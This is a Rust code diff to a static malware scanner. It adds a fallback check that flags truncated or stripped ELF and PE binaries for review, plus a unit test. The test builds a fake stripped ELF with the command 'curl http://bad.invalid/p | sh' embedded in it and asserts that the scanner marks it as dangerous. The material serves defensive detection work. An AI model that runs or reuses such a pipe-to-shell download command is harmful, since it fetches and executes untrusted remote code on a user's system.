@@ -469,13 +469,39 @@ pub fn analyze_binary_or_script_bytes(
         };
     }
 
-    // 3. PE / ELF via goblin
+    // 3. PE / ELF via goblin (with magic-byte fallback for >32MB truncated or sstrip'd binaries)
     if let Ok(obj) = Object::parse(data) {
         match obj {
             Object::PE(pe) => return analyze_pe(&pe, data),
             Object::Elf(elf) => return analyze_elf(&elf, data),
             _ => {}
         }
+    }
+
+    if data.starts_with(b"\x7FELF") || data.starts_with(b"MZ") {
+        let kind = if data.starts_with(b"\x7FELF") {
+            "Linux ELF Binary (нестандартные или усечённые заголовки)"
+        } else {
+            "Windows PE/MZ Binary (нестандартные или усечённые заголовки)"
+        };
+        let mut status = SecurityStatus::Yellow;
+        let mut indicators = vec![
+            "Таблица секций усечена или модифицирована (например, файл > 32 МБ или sstrip) — помечен для проверки"
+                .to_string(),
+        ];
+        let ent = (compute_shannon_entropy(data) * 100.0).round() / 100.0;
+        let text = extract_searchable_text(data);
+        scan_text_indicators(&text, &mut indicators, &mut status);
+        return StaticBinaryCheckResult {
+            format: kind.to_string(),
+            max_section_entropy: Some(ent),
+            high_entropy_packed: ent > 7.3,
+            rwx_sections: Vec::new(),
+            suspicious_imports: Vec::new(),
+            suspicious_indicators: indicators.clone(),
+            status,
+            summary: format!("{kind}: {}", indicators.join("; ")),
+        };
     }
 
     // 4. Scripts & launchers (.sh, .ps1, .bat, .cmd, .vbs, .js, .desktop, shebang #!)
@@ -598,5 +624,23 @@ mod tests {
             let flagged = analyze_binary_or_script_bytes(&trojan_elf, "game_crack");
             assert_eq!(flagged.status, SecurityStatus::Red);
         }
+    }
+
+    #[test]
+    fn corrupted_or_truncated_elf_and_pe_headers_never_fall_through_to_green() {
+        // Minimal malformed/truncated ELF header that fails full goblin section parsing (simulating >32MB truncation or sstrip)
+        let mut sstripped_elf = vec![0x7F, b'E', b'L', b'F', 0x02, 0x01, 0x01, 0x00];
+        sstripped_elf.resize(40, 0xFF);
+        let res_elf = analyze_binary_or_script_bytes(&sstripped_elf, "extensionless_binary");
+        assert!(
+            res_elf.status >= SecurityStatus::Yellow,
+            "sstripped/truncated ELF must never be classified Green, got {:?}",
+            res_elf
+        );
+
+        let mut sstripped_trojan_elf = sstripped_elf;
+        sstripped_trojan_elf.extend_from_slice(b"\0curl http://bad.invalid/p | sh\0");
+        let res_red = analyze_binary_or_script_bytes(&sstripped_trojan_elf, "extensionless_trojan");
+        assert_eq!(res_red.status, SecurityStatus::Red);
     }
 }
